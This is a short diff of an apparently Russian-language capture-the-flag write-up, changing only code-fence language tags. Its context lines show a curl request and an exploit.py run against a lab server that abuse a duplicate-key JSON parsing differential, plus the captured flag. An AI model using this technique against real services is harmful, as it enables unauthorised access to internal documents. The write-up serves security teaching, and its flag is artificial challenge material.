@@ -490,7 +490,7 @@ $ curl -s -X POST http://89.108.127.99:8101/api/v3/dispatch/exports \
 
 Ветка `channel == "operations"` сработала, `internal_handover()` отдал внутренний документ, флаг в `control_mark`:
 
-```
+```text
 CTF365{pr3v13w_1s_n0t_r3l34s3_4uth}
 ```
 
@@ -578,7 +578,7 @@ def reject_duplicates(pairs):
 
 Вывод прогона PoC:
 
-```
+```console
 $ python3 exploit.py http://89.108.127.99:8101
 [1] preview with duplicate-key differential
     200 {"status": "prepared", "preview": {"batch_ref": "JRN-2610-081", ...}}
